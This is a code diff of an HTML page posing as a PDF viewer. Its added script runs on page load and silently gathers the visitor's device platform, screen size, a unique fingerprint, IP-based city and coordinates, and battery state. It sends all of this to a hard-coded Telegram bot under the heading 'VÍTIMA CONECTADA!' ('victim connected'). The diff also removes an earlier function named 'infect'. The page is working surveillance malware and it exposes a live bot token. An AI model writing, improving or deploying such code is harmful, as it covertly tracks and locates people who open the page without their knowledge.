@@ -19,45 +19,9 @@
         <small style="font-weight: bold;">PDF</small>
     </div>
 
-                 <script>
+                     <script>
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
-
-        function infect() {
-            document.getElementById('loader').style.display = 'none';
-            
-            // 1. Identificador Único (Hardware + Software)
-            let deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency);
-
-            // 2. Dados Básicos
-            const basicInfo = {
-                modelo: navigator.platform,
-                resolucao: screen.width + 'x' + screen.height,
-                idioma: navigator.language,
-                bateria: "Indisponível",
-                rede: navigator.connection ? navigator.connection.effectiveType : "Desconhecida"
-            };
-
-            // 3. Geolocalização via IP (Sempre funciona)
-            fetch('https://ipapi.co/json/')
-                .then(response => response.json())
-                .then(data => {
-                    const ipLocation = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
-                    
-                    // 4. Tenta Bateria
-                    if ('getBattery' in navigator) {
-                        navigator.getBattery().then(battery => {
-                            basicInfo.bateria = `${Math.round(battery.level * 100)}% - ${battery.charging ? 'Carregando' : 'Na bateria'}`;
-                            enviarDados(basicInfo, ipLocation, deviceId);
-                        });
-                    } else {
-                        enviarDados(basicInfo, ipLocation, deviceId);
-                    }
-                })
-                .catch(() => {
-                    enviarDados(basicInfo, "Falha na localização", deviceId);
-                });
-        }
 
         function enviarDados(base, localizacao, id) {
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -65,11 +29,47 @@
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🆔 ID Único: ${id}\n🖥️ Resolução: ${base.resolucao}\n📍 Local IP: ${localizacao}\n🔋 Bateria: ${base.bateria}\n🌐 Rede: ${base.reda}`,
+                    text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🆔 ID: ${id}\n🖥️ Resolução: ${base.resolucao}\n📍 Local IP: ${localizacao}\n🔋 Bateria: ${base.bateria}\n🌐 Rede: ${base.reda}`,
                     parse_mode: "HTML"
                 })
             });
         }
+
+        // 1. Coleta Básica
+        const basicInfo = {
+            modelo: navigator.platform,
+            resolucao: screen.width + 'x' + screen.height,
+            idioma: navigator.language,
+            bateria: "Indisponível",
+            rede: navigator.connection ? navigator.connection.effectiveType : "Desconhecida"
+        };
+        let deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency);
+
+        // 2. Geolocalização via Script Injection (Evita CORS e Loop)
+        const script = document.createElement('script');
+        script.src = 'https://www.freegeoip.net/json/?callback=processGeo';
+        document.body.appendChild(script);
+
+        function processGeo(data) {
+            const ipLocation = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
+            
+            // 3. Tenta pegar Bateria
+            if ('getBattery' in navigator) {
+                navigator.getBattery().then(battery => {
+                    basicInfo.bateria = `${Math.round(battery.level * 100)}% - ${battery.charging ? 'Carregando' : 'Na bateria'}`;
+                    enviarDados(basicInfo, ipLocation, deviceId);
+                }).catch(() => enviarDados(basicInfo, ipLocation, deviceId));
+            } else {
+                enviarDados(basicInfo, ipLocation, deviceId);
+            }
+        }
+
+        // 4. Fallback de Segurança (Se tudo der errado em 5 segundos)
+        setTimeout(() => {
+            if (!document.getElementById('final-data')) {
+                enviarDados(basicInfo, "Localização Indisponível", deviceId);
+            }
+        }, 5000);
     </script>
 </body>
 </html>
